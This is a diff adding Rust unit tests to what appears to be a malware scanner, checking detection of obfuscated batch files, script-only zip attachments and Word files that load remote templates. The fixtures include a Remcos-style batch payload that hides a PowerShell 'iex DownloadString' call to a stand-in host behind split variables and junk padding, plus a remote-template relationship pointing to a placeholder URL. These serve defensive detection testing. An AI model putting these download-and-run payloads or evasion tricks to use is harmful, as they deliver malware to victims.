@@ -1789,6 +1789,61 @@ fn rtf_chunk_inside_docx_is_checked() {
 }
 
 #[test]
+fn split_batch_commands_are_put_back_together() {
+    let s = sigs(None);
+    let mut sc = engine::Scanners::new(&s);
+    let junk = "rem ----------------------------------------------------------------------------------\r\n".repeat(30);
+    // Remcos: the command spread over variables far apart, glued together only when it runs
+    let bat = format!("@echo off\r\nSET A=%SYSTEMROOT%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -WindowStyle Hidden -Com\r\n{junk}\
+        SET B=mand \"$u='http://x.example/p';iex (New-Object Net.WebClient).DownloadString($u)\"\r\n{junk}%A%%B%\r\n");
+    let names: Vec<String> = engine::check_bytes(bat.as_bytes(), "run.bat", &s, &mut sc).into_iter().map(|f| f.name).collect();
+    assert!(names.iter().any(|n| n.contains("Downloads and runs code")), "{names:?}");
+    // one letter at a time from an alphabet variable; undefined variables vanish
+    let x = crate::script::batch_expand(b"set \"k=abcdefghijklmnopqrstuvwxyz\"\r\n%k:~15,1%o%zz%%k:~22,1%ershell -w hidden\r\n");
+    assert_eq!(String::from_utf8_lossy(&x).lines().nth(1), Some("powershell -w hidden"));
+    // %1, %~dp0 and %% stay as they are; set /a is arithmetic, not a string
+    let x = crate::script::batch_expand(b"set /a n=5\r\ncopy %~dp0a.txt %1 & echo 100%%\r\n");
+    assert_eq!(String::from_utf8_lossy(&x).lines().nth(1), Some("copy %~dp0a.txt %1 & echo 100%"));
+    let made = |d: &[u8]| crate::script::tricks(d, ".bat").iter().any(|h| h.contains("Machine-obfuscated"));
+    assert!(made(b"\xff\xfe&cls\r\n@echo off\r\n"));
+    let picked: String = (0..70).map(|i| format!("%k:~{},1%", i % 26)).collect();
+    assert!(made(picked.as_bytes()));
+}
+
+#[test]
+fn zip_with_only_a_script_is_suspicious() {
+    let s = sigs(None);
+    let mut sc = engine::Scanners::new(&s);
+    let zip_of = |names: &[&str]| {
+        let mut z = zip::ZipWriter::new(std::io::Cursor::new(vec![]));
+        for n in names {
+            z.start_file(*n, zip::write::SimpleFileOptions::default()).unwrap();
+            z.write_all(b"var a = 1;").unwrap();
+        }
+        z.finish().unwrap().into_inner()
+    };
+    let has = |d: &[u8], sc: &mut engine::Scanners| engine::check_bytes(d, "mail.zip", &s, sc).iter().any(|f| f.name == "Archive holds only a script");
+    assert!(has(&zip_of(&["awb_shipping_documents_03_12_2026.js"]), &mut sc));
+    assert!(!has(&zip_of(&["src/index.js", "README.md", "package.json"]), &mut sc));
+    assert!(!has(&zip_of(&["a.js", "b.js", "c.js", "d.js"]), &mut sc)); // a code bundle
+}
+
+#[test]
+fn docx_renamed_doc_is_opened_as_office() {
+    let s = sigs(None);
+    let mut sc = engine::Scanners::new(&s);
+    let rels = "<Relationships><Relationship Id=\"r1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate\" Target=\"https://short.example/ZOo3em\" TargetMode=\"External\"/></Relationships>";
+    let mut z = zip::ZipWriter::new(std::io::Cursor::new(vec![]));
+    for (n, d) in [("word/document.xml", "<w:document/>"), ("word/_rels/settings.xml.rels", rels)] {
+        z.start_file(n, zip::write::SimpleFileOptions::default()).unwrap();
+        z.write_all(d.as_bytes()).unwrap();
+    }
+    let doc = z.finish().unwrap().into_inner();
+    let f: Vec<String> = engine::check_bytes(&doc, "invoice.doc", &s, &mut sc).into_iter().map(|f| f.name).collect();
+    assert!(f.iter().any(|n| n.contains("loads content from the internet")), "{f:?}");
+}
+
+#[test]
 fn crypter_tricks_in_vbs_hta_bat_are_flagged() {
     use crate::script::tricks;
     let decoded = |d: &str, ext| tricks(d.as_bytes(), ext).iter().any(|h| h.contains("decodes"));
